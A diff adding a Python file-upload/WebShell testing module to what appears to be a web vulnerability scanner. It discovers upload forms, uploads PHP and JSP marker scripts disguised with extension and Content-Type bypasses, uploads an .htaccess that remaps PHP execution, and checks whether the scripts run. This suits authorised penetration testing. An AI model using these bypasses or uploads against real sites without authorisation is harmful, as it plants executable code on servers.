@@ -1,0 +1,205 @@
+"""
+文件上传 / WebShell 上传验证模块（主动，利用级）
+Author: 火柴 | GitHub: huocai250
+
+流程：
+  1. 从首页/爬到的页面里找带 `<input type="file">` 的表单（字段名、action）；
+  2. 用多种「扩展名 + Content-Type + 文件名截断」组合上传验证脚本；
+  3. 从响应里抽取返回的文件 URL/路径，回连访问：
+       - 命中执行标记 → 上传即执行，CRITICAL（等于拿到 WebShell）；
+       - 只回显源码  → 上传成功但未解析，HIGH；
+       - 仅 200/302  → 只确认存在上传点，MEDIUM。
+`--upload-probe-only` 或 `--no-exploit` 时只做表单能力识别，不写入任何文件。
+"""
+import re
+from urllib.parse import urljoin
+from core.scanner import BaseScanner
+from core.colors import log
+from utils.http import build_url
+
+FORM_RE = re.compile(r"<form\b[^>]*>(.*?)</form>", re.I | re.S)
+INPUT_RE = re.compile(r"<input\b[^>]*>", re.I)
+NAME_RE = re.compile(r"""name\s*=\s*["']?([\w\[\]\.\-]+)""", re.I)
+ACTION_RE = re.compile(r"""action\s*=\s*["']?([^"'\s>]+)""", re.I)
+TYPE_RE = re.compile(r"""type\s*=\s*["']?([\w\-]+)""", re.I)
+URL_IN_BODY_RE = re.compile(
+    r"""(?:https?://[^\s"'<>]+|/[^\s"'<>]*?)(?:\.(?:php\d?|phtml|pht|jsp|jspx|asp|aspx|ashx|war|jspf))\b""",
+    re.I)
+PATH_IN_BODY_RE = re.compile(
+    r"""(?:https?://[^\s"'<>]+|/[^\s"'<>]*)/
+       (?:uploads?|uploaded|files?|images?|img|media|static|assets|tmp|attach\w*)/
+       [^\s"'<>]+""", re.I | re.X)
+
+MARK = "wvs49ok"
+PHP_SHELL = "<?php echo 'wvs'.(49).'ok'; ?>"
+JSP_SHELL = '<% out.print("wvs"+49+"ok"); %>'
+
+# (文件名, 内容, Content-Type)
+VARIANTS = [
+    ("wvs.php", PHP_SHELL, "application/x-php"),
+    ("wvs.php.jpg", PHP_SHELL, "image/jpeg"),
+    ("wvs.phtml", PHP_SHELL, "image/jpeg"),
+    ("wvs.pHp", PHP_SHELL, "image/gif"),
+    ("wvs.php5", PHP_SHELL, "application/octet-stream"),
+    ("wvs.php.", PHP_SHELL, "image/png"),
+    ("wvs.jsp", JSP_SHELL, "image/jpeg"),
+    (".htaccess", "AddType application/x-httpd-php .wvs\n", "text/plain"),
+]
+
+SHELL_SNIFF = [
+    "<?php", "<%", "wvs49ok", "@eval", "Runtime.getRuntime",
+]
+
+UPLOAD_PATHS = ["/upload", "/uploads", "/api/upload", "/file/upload",
+                "/admin/upload", "/user/avatar", "/attachment/upload"]
+
+
+class UploadScanner(BaseScanner):
+    name = "upload"
+    passive = False
+
+    def run(self):
+        exploit = getattr(self.config, "exploit", True)
+        probe_only = getattr(self.config, "upload_probe_only", False)
+        if not exploit or probe_only:
+            log("INFO", "上传检测（仅识别表单能力，不写入文件）...")
+        else:
+            log("INFO", "文件上传 / WebShell 验证（利用级）...")
+
+        forms = self._discover_forms()
+        if not forms:
+            log("INFO", "  未发现文件上传表单")
+        for page, action, field, extra in forms:
+            self._test(page, action, field, extra)
+
+    # ---------- 表单发现 ----------
+
+    def _discover_forms(self):
+        pages = [self.target]
+        for ip in self.ctx.injection_points[:40]:
+            pages.append(ip["url"])
+        seen, out = set(), []
+        for page in pages:
+            r = self.probe_get(page)
+            if not r or not r.text:
+                continue
+            for form_html, action in self._iter_forms(r.text, page):
+                field, extra = self._file_field(form_html)
+                if not field:
+                    continue
+                key = (action, field)
+                if key in seen:
+                    continue
+                seen.add(key)
+                out.append((page, action, field, extra))
+        # 常见接口兜底
+        for path in UPLOAD_PATHS:
+            url = self.url(path)
+            if all(url != a for _, a, _, _ in out):
+                out.append((self.target, url, "file", {}))
+        return out
+
+    def _iter_forms(self, html, page):
+        for m in FORM_RE.finditer(html):
+            inner = m.group(1) or ""
+            am = ACTION_RE.search(m.group(0)[:400])
+            action = urljoin(page, am.group(1)) if am else page
+            yield inner, action
+
+    @staticmethod
+    def _file_field(inner):
+        """返回 (文件字段名, 其它普通字段 dict)。"""
+        field = ""
+        extra = {}
+        for m in INPUT_RE.finditer(inner):
+            tag = m.group(0)
+            tm = TYPE_RE.search(tag)
+            nm = NAME_RE.search(tag)
+            if not nm:
+                continue
+            name = nm.group(1)
+            if tm and tm.group(1).lower() == "file":
+                field = field or name
+            else:
+                extra[name] = "wvs"
+        return field, extra
+
+    # ---------- 上传 ----------
+
+    def _test(self, page, action, field, extra):
+        exploit = getattr(self.config, "exploit", True)
+        probe_only = getattr(self.config, "upload_probe_only", False)
+        if not exploit or probe_only:
+            self.add("文件上传", "LOW",
+                     f"发现文件上传表单: 字段 '{field}' @ {action}（未提交任何文件）",
+                     evidence=f"form action={action} field={field}",
+                     url=action, confidence="信息",
+                     tag=f"upload-form:{field}")
+            return
+
+        for filename, content, ctype in VARIANTS:
+            data = dict(extra)
+            files = {field: (filename, content.encode(), ctype)}
+            r = self.post(action, data=data, files=files)
+            if r is None:
+                continue
+            body = r.text or ""
+            if r.status_code >= 400:
+                continue
+            candidates = self._candidates(body, filename)
+            executed = False
+            for cand in candidates:
+                rr = self.get(cand)
+                if not rr or not rr.text:
+                    continue
+                if MARK in rr.text:
+                    log("VULN", f"[上传-RCE] {filename} → {cand}")
+                    self.add("文件上传", "CRITICAL",
+                             f"上传 WebShell 并执行成功（{filename}）",
+                             evidence=f"upload={action} file={filename}\n"
+                                      f"url={cand}\n{MARK} 命中",
+                             url=cand, confidence="确认")
+                    executed = True
+                    break
+                if any(s in rr.text for s in SHELL_SNIFF) and MARK not in rr.text:
+                    self.add("文件上传", "HIGH",
+                             f"上传成功但服务端未解析（{filename}）；若配合 .htaccess/"
+                             "解析配置即可执行",
+                             evidence=f"upload={action} file={filename} url={cand}",
+                             url=cand, confidence="确认")
+                    executed = True
+                    break
+            if executed:
+                return
+            if r.status_code in (200, 201, 302) and re.search(
+                    r"(success|uploaded|ok|saved|上传成功)", body, re.I):
+                self.add("文件上传", "MEDIUM",
+                         f"上传接口接受文件（{filename}，未取回执行证据）",
+                         evidence=f"upload={action} file={filename} "
+                                  f"status={r.status_code}",
+                         url=action, confidence="疑似")
+                return
+
+    def _candidates(self, body, filename):
+        """从响应里抽取文件可访问地址 + 常见猜测路径。"""
+        out = []
+        for m in URL_IN_BODY_RE.finditer(body):
+            u = m.group(0)
+            if u.startswith("http"):
+                out.append(u)
+            else:
+                out.append(self.url(u))
+        for m in PATH_IN_BODY_RE.finditer(body):
+            u = m.group(0).strip()
+            out.append(u if u.startswith("http") else self.url(u))
+        base = re.sub(r"/[^/]*$", "/", self.target)
+        for guess in ("/uploads/", "/upload/", "/files/", "/images/",
+                      "/media/", "/static/", "/tmp/"):
+            out.append(self.url(guess + filename))
+        out.append(base + filename)
+        seen, uniq = set(), []
+        for u in out:
+            if u and u not in seen:
+                seen.add(u)
+                uniq.append(u)
+        return uniq[:12]
